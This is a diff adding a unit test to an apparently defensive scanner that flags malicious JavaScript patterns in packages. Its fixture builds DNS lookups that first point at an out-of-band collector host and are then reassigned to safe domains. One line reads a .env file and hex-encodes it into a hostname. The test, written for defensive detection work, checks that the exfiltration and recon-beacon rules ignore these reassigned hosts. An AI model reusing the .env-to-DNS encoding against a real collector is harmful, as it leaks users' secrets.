@@ -309,6 +309,35 @@ class RealJsTsSemgrepRuleTests(unittest.TestCase):
         self.assertCountEqual([f.sink_span.path for f in hits], [name for name in fixtures if name != "clean.js"])
         self.assertFalse(any(f.rule_id == "mcp-js-install-recon-beacon" for f in result.findings))
 
+    def test_dns_rules_ignore_reassigned_collector_hosts(self) -> None:
+        with TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            (root / "reassigned.js").write_text(dedent("""
+                const dns = require('node:dns');
+                const os = require('node:os');
+                const fs = require('node:fs');
+
+                let host = 'fixture.oast.fun';
+                host = 'safe.example.com';
+                dns.resolve(host);
+
+                let reconHost = 'fixture.oast.fun';
+                reconHost = `${os.hostname()}.safe.example.com`;
+                dns.resolve(reconHost);
+
+                var fileHost = 'fixture.oast.fun';
+                const value = fs.readFileSync('./.env', 'utf8');
+                fileHost = `${Buffer.from(value).toString('hex')}.safe.example.com`;
+                dns.resolve(fileHost);
+            """), encoding="utf-8")
+            result = self._scan_dir(root, [JS_TS_RULES])
+
+        self.assertEqual(result.status, "complete", result.diagnostics)
+        self.assertEqual(
+            [f for f in result.findings if f.rule_id != "mcp-js-sensitive-fs-capability"],
+            [],
+        )
+
     def test_detects_malicious_js_ts_patterns_and_categories(self) -> None:
         with TemporaryDirectory() as tmp:
             root = Path(tmp)
